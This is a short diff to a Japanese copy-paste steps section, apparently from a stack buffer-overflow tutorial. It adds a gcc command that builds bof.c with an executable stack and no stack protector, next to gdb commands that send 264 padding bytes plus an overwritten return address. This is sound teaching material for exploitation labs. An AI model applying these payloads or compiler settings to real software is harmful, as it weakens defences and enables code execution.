@@ -45,6 +45,8 @@ EOF
 <details><summary>【手順】 コピペ用</summary><div>
 
 ```
+gcc -m64 bof.c -o bof -z execstack -fno-stack-protector
+
 run $(python -c 'print("A" * 264 + "\x7f\xff\xff\xff\xdc\x90"[::-1])')
 run $(python -c 'print("A" * 264)')
 x/20xg $rsp
